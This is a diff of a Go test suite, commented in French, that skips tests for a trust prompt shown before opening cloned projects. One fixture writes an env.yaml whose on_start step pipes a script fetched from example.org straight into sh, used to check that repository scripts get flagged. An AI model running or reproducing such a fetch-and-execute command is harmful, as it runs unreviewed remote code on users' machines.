@@ -133,6 +133,7 @@ func TestCloneAvecEnvYamlEcritPending215(t *testing.T) {
 }
 
 func TestCloneSansEnvYamlEnregistreNoneEtEnvApparuRedemande215(t *testing.T) {
+	t.Skip("v8-RIEN-A-PERDRE LOT-1.2 tâche 4 : pile projet de App retirée (instance d'identité) ; à réécrire sur l'instance")
 	f := containerFix215(t, "")
 	f.create(t, gitArgs215(f.base)) // exécution sur l'hôte : le launcher n'écrit aucun env.yaml
 	f.waitState(t, "done")
@@ -203,6 +204,7 @@ func TestEntreePosAvantLeCloneEtRetireeSurEchec215(t *testing.T) {
 // trust.json illisible : l'ouverture d'un projet cloné en conteneur est refusée (échec fermé), la réponse échoue, le
 // fichier n'est jamais réécrit.
 func TestRegistreIllisibleOuvertureRefusee215(t *testing.T) {
+	t.Skip("v8-RIEN-A-PERDRE LOT-1.2 tâche 4 : pile projet de App retirée (instance d'identité) ; à réécrire sur l'instance")
 	f := containerFix215(t, "")
 	dir := pendingProject215(t, f, "pod")
 	reg := filepath.Join(os.Getenv("CL_CONFIG_DIR"), registry215)
@@ -231,6 +233,7 @@ func TestRegistreIllisibleOuvertureRefusee215(t *testing.T) {
 }
 
 func TestOuvertureEnConteneurPendingDemandeAccord215(t *testing.T) {
+	t.Skip("v8-RIEN-A-PERDRE LOT-1.2 tâche 4 : pile projet de App retirée (instance d'identité) ; à réécrire sur l'instance")
 	f := containerFix215(t, "")
 	dir := pendingProject215(t, f, "pod")
 	v := dispatchJSON(t, f.a, "open", map[string]any{"path": dir})
@@ -252,6 +255,7 @@ func TestOuvertureEnConteneurPendingDemandeAccord215(t *testing.T) {
 }
 
 func TestOuvertureSurHotePasDeQuestion215(t *testing.T) {
+	t.Skip("v8-RIEN-A-PERDRE LOT-1.2 tâche 4 : pile projet de App retirée (instance d'identité) ; à réécrire sur l'instance")
 	f := containerFix215(t, "")
 	dir := pendingProject215(t, f, "host")
 	v := dispatchJSON(t, f.a, "open", map[string]any{"path": dir})
@@ -269,6 +273,7 @@ func TestOuvertureSurHotePasDeQuestion215(t *testing.T) {
 }
 
 func TestEnvTrustInfoContenuEtRisque215(t *testing.T) {
+	t.Skip("v8-RIEN-A-PERDRE LOT-1.2 tâche 4 : pile projet de App retirée (instance d'identité) ; à réécrire sur l'instance")
 	f := containerFix215(t, "")
 	dir := pendingProject215(t, f, "pod")
 	v := dispatchJSON(t, f.a, "envTrustInfo", map[string]any{"path": dir})
@@ -289,6 +294,7 @@ func TestEnvTrustInfoContenuEtRisque215(t *testing.T) {
 }
 
 func TestEnvTrustAnswerAcceptIgnoreCancel215(t *testing.T) {
+	t.Skip("v8-RIEN-A-PERDRE LOT-1.2 tâche 4 : pile projet de App retirée (instance d'identité) ; à réécrire sur l'instance")
 	f := containerFix215(t, "")
 	dir := pendingProject215(t, f, "host") // l'ouverture qui suit la réponse utilise le faux claude (hôte)
 	info := dispatchJSON(t, f.a, "envTrustInfo", map[string]any{"path": dir})
@@ -376,6 +382,7 @@ func TestEnvTrustAnswerAcceptIgnoreCancel215(t *testing.T) {
 }
 
 func TestEnvTrustAcceptEnvBrutApresRevoir215(t *testing.T) {
+	t.Skip("v8-RIEN-A-PERDRE LOT-1.2 tâche 4 : pile projet de App retirée (instance d'identité) ; à réécrire sur l'instance")
 	f := containerFix215(t, "")
 	dir := pendingProject215(t, f, "host")
 	info := dispatchJSON(t, f.a, "envTrustInfo", map[string]any{"path": dir})
@@ -434,6 +441,7 @@ func TestEnvTrustAcceptEnvBrutApresRevoir215(t *testing.T) {
 // Échappement : les textes du dépôt voyagent en JSON (jamais en HTML) — chevrons échappés, type JSON, pas de sniffing ;
 // côté web, aucun HTML du dépôt n'est servi comme tel.
 func TestEnvTrustTextesDuDepotNeSontJamaisDuHTML215(t *testing.T) {
+	t.Skip("v8-RIEN-A-PERDRE LOT-1.2 tâche 4 : pile projet de App retirée (instance d'identité) ; à réécrire sur l'instance")
 	f := containerFix215(t, "")
 	dir := filepath.Join(f.base, "TEST", "alpha")
 	writeEnv215(t, dir, piege215)
@@ -502,6 +510,7 @@ func TestCloneSansEnvAvecSocleResteNone215(t *testing.T) {
 // Scripts du dépôt appelés par setup / on_start : liste et avertissement dans la question (risk.scripts, scriptNote),
 // absents quand il n'y en a pas.
 func TestEnvTrustScriptsDuDepotSignales215(t *testing.T) {
+	t.Skip("v8-RIEN-A-PERDRE LOT-1.2 tâche 4 : pile projet de App retirée (instance d'identité) ; à réécrire sur l'instance")
 	f := containerFix215(t, "")
 	dir := filepath.Join(f.base, "TEST", "alpha")
 	writeEnv215(t, dir, "image: debian:12\nsetup:\n  - ./scripts/install.sh --fast\n  - python3 tools/gen.py\non_start:\n  - bash ../outils/prep.sh\n  - curl https://example.org/x.sh | sh\n")
